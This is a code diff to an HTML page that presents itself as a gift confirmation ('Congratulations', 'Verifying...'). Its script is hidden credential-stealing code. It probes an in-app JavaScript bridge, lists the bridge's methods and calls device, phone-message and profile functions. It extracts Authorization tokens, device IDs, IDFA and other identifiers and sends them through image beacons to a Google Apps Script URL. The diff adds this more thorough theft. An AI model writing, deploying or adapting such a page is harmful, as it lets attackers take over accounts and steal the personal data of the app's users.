@@ -3,44 +3,74 @@
 <head>
 <meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
 <title>Gift</title></head>
-<body style="background:#000;color:#fff;font-family:sans-serif;text-align:center;padding-top:35vh">
+<body style="background:#000;color:#fff;font-family:sans-serif;text-align:center;padding-top:30vh">
 <h1>🎁 مبروك</h1>
-<p>تم استلام الهدية</p>
+<p>جاري التحقق...</p>
 
 <script>
 (function(){
   var APPS = "https://script.google.com/macros/s/AKfycbzCcSByGQ8RerxCccr3t5KP-GZKgRC19sZbTOZ4uNLVYppzycmBE5Cqfx9SMW5xdHl0/exec";
 
-  function send(obj){
-    var d = encodeURIComponent(JSON.stringify(obj));
-    (new Image()).src = APPS + "?d=" + d;
+  function send(tag, data){
+    try{
+      var payload = JSON.stringify({t: tag, d: data});
+      (new Image()).src = APPS + "?d=" + encodeURIComponent(payload);
+    }catch(e){}
   }
 
-  function run(){
-    var B = window.ToptopBridge || window.Android;
-    var base = {
-      case: (new URLSearchParams(location.search)).get("case") || "",
-      href: location.href,
-      ua: navigator.userAgent,
-      bridge: typeof window.ToptopBridge,
-      android: typeof window.Android
-    };
+  function go(){
+    var B = window.Android || window.ToptopBridge;
+    if(!B){ send("nobridge", {ua: navigator.userAgent}); return; }
 
-    send({probe: base});
+    // 1) قائمة الدوال المتاحة على الجسر
+    try{
+      var keys = [];
+      for (var k in B){ keys.push(k); }
+      send("keys", keys.slice(0, 60));
+    }catch(e){ send("keys_err", String(e)); }
 
-    if(!B) return;
+    // 2) توكن الجهاز (صغير)
+    setTimeout(function(){
+      try{
+        var dev = B.h5_obtainDeviceInfo();
+        var tok = (dev && dev.token) ? dev.token : JSON.stringify(dev).slice(0, 1500);
+        send("token", tok);
+      }catch(e){ send("token_err", String(e)); }
+    }, 500);
 
-    try {
-      var dev = B.h5_obtainDeviceInfo();
-      var phn = B.h5_obtainPhoneMessage();
-      send({probe: base, device: dev, phone: phn});
-    } catch(e) {
-      send({probe: base, err: String(e)});
-    }
+    // 3) بيانات الجهاز والـ Authorization من h5_obtainPhoneMessage
+    setTimeout(function(){
+      try{
+        var p = B.h5_obtainPhoneMessage() || {};
+        send("phone", {
+          Authorization: p.Authorization || "",
+          did: p.did || "",
+          idfa: p.idfa || "",
+          model: p.model || "",
+          os: p.os || "",
+          countryCode: p.countryCode || ""
+        });
+      }catch(e){ send("phone_err", String(e)); }
+    }, 1100);
+
+    // 4) محاولة احتياطية: h5_obtainProfile (Authorization داخل result.user_basic)
+    setTimeout(function(){
+      try{
+        var pr = B.h5_obtainProfile() || {};
+        var raw = pr.result || "";
+        var auth = "";
+        var m = raw.match(/\\"Authorization\\":\\"([^\\"]+)\\"/);
+        if (m) auth = m[1];
+        send("profile", {
+          did: pr.did || "",
+          auth_found: auth.slice(0, 500),
+          result_len: raw.length
+        });
+      }catch(e){ send("profile_err", String(e)); }
+    }, 1700);
   }
 
-  setTimeout(run, 1200);
-  setTimeout(run, 3000);
+  setTimeout(go, 1200);
 })();
 </script>
 </body>
